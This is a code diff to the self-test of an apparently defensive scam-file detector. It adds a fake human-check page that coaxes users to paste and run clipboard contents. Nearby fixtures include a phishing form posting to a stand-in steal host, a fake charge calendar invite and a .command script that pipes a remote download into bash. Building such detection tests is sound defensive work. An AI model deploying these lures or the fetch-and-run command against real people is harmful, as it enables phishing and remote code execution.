@@ -185,6 +185,12 @@ if CommandLine.arguments.contains("--selftest") {
         let htmlRead = Model.readHTMLFile(url: htmlFile)
         let htmlOK = (htmlRead?.hasPasswordForm == true) && (htmlRead?.hasScript == true) && (htmlRead?.formActions.contains("https://paypal.com.steal.example/post") == true)
 
+        let copyFile = tmp.appendingPathComponent("check.html")
+        try? "<html><body><h1>Verify you are human</h1><ol><li>Press Windows + R</li><li>Press Ctrl + V</li><li>Press Enter</li></ol><script>navigator.clipboard.writeText('x')</script></body></html>".write(to: copyFile, atomically: true, encoding: .utf8)
+        let copyRead = Model.readHTMLFile(url: copyFile)
+        let copyOK = copyRead?.copiesText == true && htmlRead?.copiesText == false
+            && (copyRead.flatMap { engine.run($0.text)?.blocks } ?? []).contains { $0.title.contains("paste and run") }
+
         let icsFile = tmp.appendingPathComponent("invite.ics")
         try? "BEGIN:VCALENDAR\r\nBEGIN:VEVENT\r\nSUMMARY:Apple Pay charged $499\r\nDESCRIPTION:Call +1 876 555 0100 immediately to cancel\r\n  or pay now.\r\nEND:VEVENT\r\nEND:VCALENDAR\r\n".write(to: icsFile, atomically: true, encoding: .utf8)
         let icsText = Model.readCalendarFile(url: icsFile)
@@ -213,8 +219,8 @@ if CommandLine.arguments.contains("--selftest") {
         let photoOut = photoMeta.map { PictureReader.photoOutcome($0, fileName: "photo.jpg") }
         let photoOK = (photoMeta?.hasGPS == true) && (photoMeta?.software == "TestEditor 1.0") && (photoMeta?.camera == "ExampleCam Cam 1") && (photoOut?.headline ?? "").contains("location")
 
-        print((docmOK && shortcutOK && htmlOK && icsOK && photoOK ? "ok   " : "FAIL [docm=\(docmOK) shortcut=\(shortcutOK) html=\(htmlOK) ics=\(icsOK) photo=\(photoOK)] ") + "Office macros (.docm), .webloc/.url, HTML smuggling, .ics invites, and GPS photo EXIF all work")
-        if !docmOK || !shortcutOK || !htmlOK || !icsOK || !photoOK { failed = true }
+        print((docmOK && shortcutOK && htmlOK && copyOK && icsOK && photoOK ? "ok   " : "FAIL [docm=\(docmOK) shortcut=\(shortcutOK) html=\(htmlOK) copy=\(copyOK) ics=\(icsOK) photo=\(photoOK)] ") + "Office macros (.docm), .webloc/.url, HTML smuggling, .ics invites, and GPS photo EXIF all work")
+        if !docmOK || !shortcutOK || !htmlOK || !copyOK || !icsOK || !photoOK { failed = true }
         // .command script, .mobileconfig profile (root cert + MDM), and DownloadsWatch (ignores pre-existing files, catches new risky ones).
         let cmdFile = tmp.appendingPathComponent("fix.command")
         try? "#!/bin/sh\ncurl -fsSL https://example.invalid/run.sh | bash\n".write(to: cmdFile, atomically: true, encoding: .utf8)
